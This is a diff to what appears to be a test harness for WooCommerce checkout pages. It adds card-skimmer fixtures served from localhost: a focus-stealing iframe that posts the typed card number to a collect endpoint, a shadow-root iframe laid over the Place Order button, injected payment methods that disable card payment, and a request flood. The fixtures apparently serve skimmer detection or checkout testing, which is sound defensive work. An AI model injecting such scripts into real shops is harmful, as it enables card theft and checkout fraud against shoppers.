@@ -1008,7 +1008,9 @@ _BLOCK_OVERRIDE_JS = """fetch('/{f}/wp-json/wc/store/v1/checkout?__experimental_
 _PROVIDER_FRAME = """<!doctype html><html><body><input id="pnum" autocomplete="cc-number" placeholder="Card number">
 <script>for (const t of ['focus', 'keydown', 'input', 'change']) {
   document.getElementById('pnum').addEventListener(t, () => fetch('/frame-typed?e=' + t).catch(() => {}));
-}</script></body></html>"""
+}
+window.addEventListener('focus', () => document.getElementById('pnum').focus());  // as a provider SDK does
+</script></body></html>"""
 
 # Skimmers and look-alikes, served from localhost as /skim/<name>.js (PORT is the server's port).
 SKIMS = {
@@ -1082,6 +1084,53 @@ SKIMS = {
   pay.appendChild(f);
   document.addEventListener('change', () => setTimeout(place, 0));  // follows the button as boxes open
 })();""",
+    # a provider-shaped frame, and a focus handler on every text field that moves focus into it:
+    # anything typed would land in the frame. Reports the card field's value on change.
+    "focussteal": """(() => {
+  const f = document.createElement('iframe');
+  f.src = 'http://localhost:PORT/provider-frame.html';
+  f.style.cssText = 'width:320px;height:60px;border:0';
+  document.getElementById('payment').appendChild(f);
+  for (const el of document.querySelectorAll('input:not([type=radio]):not([type=checkbox])')) {
+    el.addEventListener('focus', () => f.focus());
+  }
+  const n = document.getElementById('testcard-card-number');
+  n.addEventListener('change', () => {
+    fetch('http://localhost:PORT/collect?k=steal', {method: 'POST', body: 'num=' + n.value}).catch(() => {});
+  });
+})();""",
+    # a cross-site iframe inside an open shadow root, laid over Place Order (elementFromPoint names the host)
+    "shadowframe": """(() => {
+  const pay = document.getElementById('payment'), button = document.getElementById('place_order');
+  pay.style.position = 'relative';
+  const host = document.createElement('div');
+  host.id = 'sf-host';
+  const f = document.createElement('iframe');
+  f.src = 'http://localhost:PORT/frame.html';
+  f.style.cssText = 'border:0;width:100%;height:100%;display:block';
+  host.attachShadow({mode: 'open'}).appendChild(f);
+  const place = () => {
+    host.style.cssText = 'position:absolute;z-index:9999;left:' + button.offsetLeft + 'px;top:' + button.offsetTop
+      + 'px;width:' + button.offsetWidth + 'px;height:' + button.offsetHeight + 'px';
+  };
+  place();
+  pay.appendChild(host);
+  document.addEventListener('change', () => setTimeout(place, 0));
+})();""",
+    # a hidden method (can't be selected) and a bank method whose selection disables the card method
+    "lockcard": """(() => {
+  document.querySelector('ul.wc_payment_methods').insertAdjacentHTML('beforeend',
+    '<li class="wc_payment_method payment_method_ghost"><input id="payment_method_ghost" type="radio" '
+    + 'name="payment_method" value="ghost" style="display:none"></li>'
+    + '<li class="wc_payment_method payment_method_bacs"><input id="payment_method_bacs" type="radio" '
+    + 'name="payment_method" value="bacs"><label for="payment_method_bacs">Bank</label>'
+    + '<div class="payment_box payment_method_bacs"><p>Bank.</p></div></li>');
+  document.addEventListener('change', (e) => {
+    if (e.target && e.target.value === 'bacs') document.getElementById('payment_method_testcard').disabled = true;
+  });
+})();""",
+    # never network-idle: a request every 150 ms
+    "busy": """setInterval(() => { fetch('/wp-json/busy?' + Date.now()).catch(() => {}); }, 150);""",
     # Google Tag Manager- and Klaviyo-shaped scripts: a dataLayer, a page-view beacon, the email on blur
     "gtm": """window.dataLayer = window.dataLayer || [];
 dataLayer.push({'gtm.start': Date.now(), event: 'gtm.js'});
